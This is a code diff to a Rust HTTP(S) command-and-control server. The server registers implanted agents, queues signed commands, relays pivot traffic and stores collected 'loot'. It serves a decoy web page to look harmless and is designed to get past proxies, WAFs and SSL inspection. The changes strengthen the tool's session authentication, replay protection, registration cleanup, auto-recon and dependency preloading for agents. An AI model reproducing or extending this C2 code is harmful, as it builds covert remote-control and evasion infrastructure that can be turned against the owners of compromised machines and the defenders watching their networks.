@@ -5,10 +5,10 @@
 // traverse corporate proxies, WAFs, and SSL inspection appliances.
 //
 // Protocol:
-//   POST / or /register        -> Agent registration (ClientHello JSON in body)
-//                                Returns session_token + queued commands
-//   GET any other path         -> Agent polls for commands (X-Session-Token header)
-//   POST any other path        -> Agent sends command responses
+// POST / or /register -> Agent registration (ClientHello JSON in body)
+// Returns session_token + queued commands
+// GET any other path -> Agent polls for commands (X-Session-Token header)
+// POST any other path -> Agent sends command responses
 //
 // Non-C2 traffic gets a decoy page so the listener looks like a normal web server.
 
@@ -125,6 +125,7 @@ impl HttpC2State {
         inner.token_map.retain(|_, id| !evict_set.contains(id));
         for id in evict_ids {
             self.sessions.remove(&id);
+            crate::server::deps::session_keyring().drop(id);
             inner.signing_keys.remove(&id);
             inner.cmd_queues.remove(&id);
             inner.counters.remove(&id);
@@ -173,8 +174,10 @@ impl HttpC2State {
             let req_id = *counter;
 
             if let Some(signing_key) = inner.signing_keys.get(&session_id) {
+                // Bind the caller's session id - it is part of the signed
+                // blob; a constant here weakened session binding.
                 let mut cmd = SecuredCommand {
-                    session_id: "sess".to_string(),
+                    session_id: session_id.to_string(),
                     counter: req_id,
                     nonce: rand::random(),
                     timestamp: Utc::now(),
@@ -267,6 +270,7 @@ impl HttpC2State {
         // indefinitely until OOM.
         for &sid in &stale_set {
             self.sessions.remove(&sid);
+            crate::server::deps::session_keyring().drop(sid);
         }
         let mut pivots = self.pivot_sessions.lock().unwrap_or_else(|e| e.into_inner());
         let stale_pivots: Vec<(u32, u32)> = pivots.keys()
@@ -529,18 +533,17 @@ async fn handle_stage(
 #[doc(hidden)]
 pub fn http_tls_acceptor(cert_pem: &[u8], key_der: &[u8]) -> Result<tokio_rustls::TlsAcceptor, String> {
     use tokio_rustls::rustls;
-    let certs: Vec<rustls::Certificate> = rustls_pemfile::certs(&mut std::io::BufReader::new(cert_pem))
-        .map_err(|e| format!("invalid HTTPS server certificate: {}", e))?
-        .into_iter()
-        .map(rustls::Certificate)
-        .collect();
+    use rustls::pki_types::{PrivateKeyDer, PrivatePkcs8KeyDer};
+    let certs: Vec<rustls::pki_types::CertificateDer<'static>> =
+        rustls_pemfile::certs(&mut std::io::BufReader::new(cert_pem))
+            .collect::<Result<_, _>>()
+            .map_err(|e| format!("invalid HTTPS server certificate: {}", e))?;
     if certs.is_empty() {
         return Err("HTTPS server certificate chain is empty".to_string());
     }
     let mut tls_config = rustls::ServerConfig::builder()
-        .with_safe_defaults()
         .with_no_client_auth()
-        .with_single_cert(certs, rustls::PrivateKey(key_der.to_vec()))
+        .with_single_cert(certs, PrivateKeyDer::Pkcs8(PrivatePkcs8KeyDer::from(key_der.to_vec())))
         .map_err(|e| format!("invalid HTTPS server key: {}", e))?;
     tls_config.alpn_protocols = vec![b"http/1.1".to_vec()];
     Ok(tokio_rustls::TlsAcceptor::from(Arc::new(tls_config)))
@@ -661,6 +664,13 @@ async fn handle_register(
         Err(_) => return decoy_page().into_response(),
     };
 
+    // Failed-registration sweep (same contract as the TLS listener): if
+    // this request is rejected before the session row exists, remove any
+    // PRISTINE package dir attributed to the announced identity so failed
+    // registrations leave no loot folders.
+    let mut reg_guard = crate::server::session::RegistrationGuard::pending();
+    reg_guard.track(&hello.hostname, &hello.computer_id);
+
     // Look up build info for authentication
     let (signing_key, profile_name, active_profile) = {
         let conn = match state.db.get() {
@@ -764,6 +774,15 @@ async fn handle_register(
                             );
                         }
                     }
+                } else {
+                    // HTTP(S) has no client-certificate equivalent: the
+                    // per-build challenge key IS the transport auth. Builds
+                    // without one (created before challenge keys existed)
+                    // would be registrable by build_id alone, so refuse and
+                    // force a rebuild with a current builder.
+                    warn!(build_id = %hello.build_id, ip = %addr.ip(),
+                        "Rejecting HTTP registration: build has no challenge_key (rebuild the agent)");
+                    return decoy_page().into_response();
                 }
 
                 (SigningKey::from_bytes(&key), name, active_profile)
@@ -816,11 +835,15 @@ async fn handle_register(
     };
     let session_token = format!("{}_{}", sess_id, uuid::Uuid::new_v4());
 
+    // Registration committed: the package (lazily created on the first
+    // artifact) now belongs to a legitimate session - disarm the sweep.
+    reg_guard.disarm();
+
     // Seed the RCM package fingerprint for this target (SPEC §5.3) - but
     // ONLY if a package already exists on disk. Registration (especially
     // from unauthenticated legacy builds) must never create a package
     // directory tree; packages are created lazily on the first artifact.
-    crate::server::session::seed_rcm_fingerprint(&hello.hostname, &hello.computer_id, &hello.os);
+    crate::server::session::ensure_rcm_package(&hello.hostname, &hello.computer_id, &hello.os);
 
     // Register session in shared state
     // The tx channel is what the API uses to send commands. We bridge it
@@ -829,10 +852,11 @@ async fn handle_register(
     let tx_recon = tx.clone();
     let last_seen = Arc::new(std::sync::atomic::AtomicI64::new(Utc::now().timestamp()));
 
+    let dep_report = hello.dep_report.clone().unwrap_or_default();
     state.sessions.insert(sess_id, Session {
         id: sess_id,
         transport: SessionTransport::Http,
-        computer_id: hello.computer_id,
+        computer_id: hello.computer_id.clone(),
         addr,
         hostname: hello.hostname.clone(),
         os: hello.os.clone(),
@@ -842,6 +866,10 @@ async fn handle_register(
         last_seen: last_seen.clone(),
         interfaces: hello.interfaces.clone(),
         hibernation_mode: hello.hibernation_mode,
+        dep_abi: dep_report.dep_abi.clone(),
+        platform: dep_report.platform.clone(),
+        capabilities: dep_report.capabilities.clone(),
+        cached_deps: dep_report.cached_deps.clone(),
     });
 
     {
@@ -852,7 +880,12 @@ async fn handle_register(
         inner.token_map.insert(session_token.clone(), sess_id);
         inner.signing_keys.insert(sess_id, signing_key);
         inner.cmd_queues.insert(sess_id, VecDeque::new());
-        inner.counters.insert(sess_id, 0);
+        // Same replay-guard continuity as the TLS accept path: resume the
+        // counter from this computer's full command history, not from 0.
+        let initial_counter = state.db.get()
+            .map(|conn| database::max_command_request_id_for_computer(&conn, &hello.computer_id))
+            .unwrap_or(0);
+        inner.counters.insert(sess_id, initial_counter);
         inner.profiles.insert(sess_id, active_profile);
     }
 
@@ -885,6 +918,9 @@ async fn handle_register(
     // executed server-side instead of being sent raw to the HTTP agent.
     crate::server::session::spawn_auto_recon(sess_id, state.db.clone(), tx_recon);
 
+    // Depot preload: push RCM_DEP_PRELOAD deps the agent lacks.
+    crate::server::deps::spawn_preload(sess_id, state.sessions.clone(), state.db.clone());
+
     // Return session token + any queued commands. Positional array mirrors
     // the agent-side RegisterResponse seq struct in
     // src/agent/http_transport.rs: [token, commands].
@@ -897,6 +933,7 @@ async fn handle_register(
 pub enum HttpOutboundItem {
     Pivot(PivotFrame),
     Result(CommandResponse),
+    DepEvent(crate::common::DepEvent),
 }
 
 /// Pivot frames classify first, mirroring the raw-stream reader and the
@@ -906,7 +943,17 @@ pub fn parse_http_outbound(body: &[u8]) -> Option<HttpOutboundItem> {
     if let Ok(frame) = serde_json::from_slice::<PivotFrame>(body) {
         return Some(HttpOutboundItem::Pivot(frame));
     }
-    serde_json::from_slice::<CommandResponse>(body).ok().map(HttpOutboundItem::Result)
+    if let Ok(resp) = serde_json::from_slice::<CommandResponse>(body) {
+        return Some(HttpOutboundItem::Result(resp));
+    }
+    // Dep ledger events are named JSON objects ({"type":"dep_event",...})
+    // and can never parse as the positional PivotFrame/CommandResponse seqs.
+    if let Ok(ev) = serde_json::from_slice::<crate::common::DepEvent>(body) {
+        if ev.r#type == "dep_event" {
+            return Some(HttpOutboundItem::DepEvent(ev));
+        }
+    }
+    None
 }
 
 fn remove_http_pivot(state: &HttpC2State, parent_id: u32, child_id: u32) -> Option<HttpPivotSession> {
@@ -1108,8 +1155,11 @@ async fn handle_c2_or_decoy(
                 }
                 Some(HttpOutboundItem::Result(resp)) => {
                     crate::server::session::process_response(
-                        sess_id, resp, &state.results, &state.db,
+                        sess_id, resp, &state.results, &state.db, &state.sessions,
                     ).await;
+                }
+                Some(HttpOutboundItem::DepEvent(ev)) => {
+                    crate::server::deps::process_dep_event(&state.db, &state.sessions, sess_id, &ev);
                 }
                 None => {}
             }
